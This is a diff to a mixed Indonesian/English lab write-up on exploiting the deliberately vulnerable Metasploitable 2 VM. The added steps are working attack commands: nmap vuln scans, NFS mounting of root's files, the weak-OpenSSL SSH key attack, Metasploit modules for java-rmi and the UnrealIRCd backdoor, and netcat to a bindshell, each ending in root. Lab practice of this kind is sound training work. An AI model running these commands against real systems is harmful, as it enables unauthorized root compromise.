@@ -20,6 +20,8 @@ login default untuk metasploitable >  **msfadmin:msfadmin**
 
 nmap -Pn -sV (ip korban)
 
+nmap -sV -sC (ip korban)
+
 ***
 
 ### Exploitasi Port 21 - FTP - vsftpd 2.3.4
@@ -65,6 +67,8 @@ _root_
 
 ### Exploitasi Port 22 - SSH
 
+**nmap -sV -sC (ipkorban) -p 22 --script vuln**
+
 **Menggunakan exploit dari metasploit auxiliary/scanner/ssh/ssh_login**
 
 _[msf](Jobs:0 Agents:0) exploit(unix/ftp/vsftpd_234_backdoor) >> use auxiliary/scanner/ssh/ssh_login_
@@ -99,10 +103,11 @@ _[*] Scanned 1 of 1 hosts (100% complete)_
 
 _[*] Auxiliary module execution completed_
 
-
 ***
 
 ### Exploitasi Port 23 - TELNET
+
+**nmap -sV -sC (ipkorban) -p 23 --script vuln**
 
 **Credential Capture by Wireshark**
 
@@ -210,6 +215,10 @@ _Linux metasploitable 2.6.24-16-server #1 SMP Thu Apr 10 13:58:00 UTC 2008 i686 
 
 ### Exploitasi Port 25 - SMTP
 
+**nmap -sV -sC (ipkorban) -p 23 --script vuln**
+
+get some result the service is vulnerable to two mitm attacks (which i skipped)
+
 **User Enumeration**
 
 _smtp-user-enum -M VRFY -U user.txt -t 192.168.100.39_
@@ -255,6 +264,16 @@ _4 results._
 
 _4 queries in 1 seconds (4.0 queries / sec)_
 
+brute forcing the password using hydra but authentication not enabled on the server
+
+***
+
+### Exploitasi Port 53 - ISC BIND 9.4.2
+
+menggunakan mesin nmap ditemukan kerentanan CVE-2008-0122 CSSV 10.0 yang menyebabkan kerusakan Memori Kode Eksekusi Denial Of Service
+
+Tidak ada modul Metasploit yang terkait dengan CVE ini atau eksploitasi online yang berfungsi
+
 ***
 
 ### Exploitasi Port 80 - PHP_CGI
@@ -287,6 +306,40 @@ _Meterpreter : php/linux_
 
 ***
 
+### Exploitasi Port 111 - RPCBIND
+
+showmount -e 192.168.130.134
+
+/*
+
+now let's take every thing
+
+sudo mount -t nfs 192.168.130.134:/ /tmp/metasp2
+
+cat /tmp/metasp2/root/.ssh/authorized_keys
+
+copy the ssh_rsa key
+
+search exploit database for openssl
+
+download the exploit 5622.tar.bz2
+
+https://www.exploit-db.com/exploits/5720
+
+tar -jxvf 5622.tar.bz2
+
+grep -lr AAAAB3NzaC1yc2EAAAABIwAAAQEApmGJFZNl0ibMNALQx7M6sGGoi4KNmj6PVxpbpG70lShHQqldJkcteZZdPFSbW76IUiPR0Oh+WBV0x1c6iPL/0zUYFHyFKAz1e6/5teoweG1jr2qOffdomVhvXXvSjGaSFwwOYB8R0QxsOWWTQTYSeBa66X6e777GVkHCDLYgZSo8wWr5JXln/Tw7XotowHr8FEGvw2zW1krU3Zo9Bzp0e0ac2U+qUGIzIu/WwgztLZs5/D9IyhtRWocyQPE+kcP+Jz2mt4y1uA73KqoXfdw5oGUkxdFo9f1nu2OwkjOc+Wv8Vw7bwkf+1RgiOMgiJ5cCs4WocyVxsXovcNnbALTp3w *.pub
+
+now we got our key 57c3115d77c56390332dc5c49978627a-5429.pub
+
+attempt to connect as a root
+
+ssh -i 57c3115d77c56390332dc5c49978627a-5429 root@192.168.1.9
+
+whoami >> root
+
+***
+
 ### Exploitasi Port 139 & 445 - SAMBA 
 
 **Menggunakan exploit dari metasploit exploit/multi/samba/usermap_script**
@@ -313,6 +366,38 @@ _whoami_
 
 _root_
 
+
+***
+
+### Eksploitasi Port 512 - exec netkit-rsh rexecd
+
+
+***
+
+### 1099/tcp open java-rmi GNU Classpath grmiregi
+
+search java rmi
+
+use 3
+
+set lhost 192.168.1.2
+
+set Rhost 192.168.1.9
+
+set payload payload/java/shell/bind_tcp
+
+run
+
+whoami >> root
+
+
+***
+
+###  1524/tcp open bindshell Metasploitable root shell
+
+nc 192.168.130.134 1524
+
+whoami >> root
 
 ***
 
@@ -458,6 +543,30 @@ _100644/rw-r--r--  1224  fil   2010-03-17 14:07:45 +0000  server.crt_
 
 _100640/rw-r-----  891   fil   2010-03-17 14:07:45 +0000  server.key_
 
+now attend previllige esclation
+
+cat /root/.ssh/authorized_keys
+
+copy the rsa key
+
+search exploit database for openssl
+
+download the exploit 5622.tar.bz2
+
+https://www.exploit-db.com/exploits/5720
+
+tar -jxvf 5622.tar.bz2
+
+grep -lr AAAAB3NzaC1yc2EAAAABIwAAAQEApmGJFZNl0ibMNALQx7M6sGGoi4KNmj6PVxpbpG70lShHQqldJkcteZZdPFSbW76IUiPR0Oh+WBV0x1c6iPL/0zUYFHyFKAz1e6/5teoweG1jr2qOffdomVhvXXvSjGaSFwwOYB8R0QxsOWWTQTYSeBa66X6e777GVkHCDLYgZSo8wWr5JXln/Tw7XotowHr8FEGvw2zW1krU3Zo9Bzp0e0ac2U+qUGIzIu/WwgztLZs5/D9IyhtRWocyQPE+kcP+Jz2mt4y1uA73KqoXfdw5oGUkxdFo9f1nu2OwkjOc+Wv8Vw7bwkf+1RgiOMgiJ5cCs4WocyVxsXovcNnbALTp3w *.pub
+
+now we got our key 57c3115d77c56390332dc5c49978627a-5429.pub
+
+attempt to connect as a root
+
+ssh -i 57c3115d77c56390332dc5c49978627a-5429 root@192.168.1.9
+
+whoami >> root
+
 
 ***
 
@@ -486,7 +595,17 @@ _[*] Auxiliary module execution completed_
 
 ### Exploitasi Port 6667 - UNREAL IRCD
 
-**Menggunakan exploit dari metasploit exploit/multi/misc/java_rmi_server*
+**Menggunakan exploit dari metasploit exploit/multi/misc/java_rmi_server**
+
+msf : search irc Unreal
+
+use exploit/unix/irc/unreal_ircd_3281_backdoor
+
+set Rhost 192.168.1.9
+
+Run
+
+whoami >> root
 
 
 ***
@@ -534,7 +653,7 @@ _Meterpreter     : java/linux_
 ***
 
 
-### Exploitasi Port 8081 - APACHE TOMCAT
+### Exploitasi Port 8180 - APACHE TOMCAT
 
 **Menggunakan exploit dari metasploit exploit/multi/http/tomcat_mgr_upload**
 
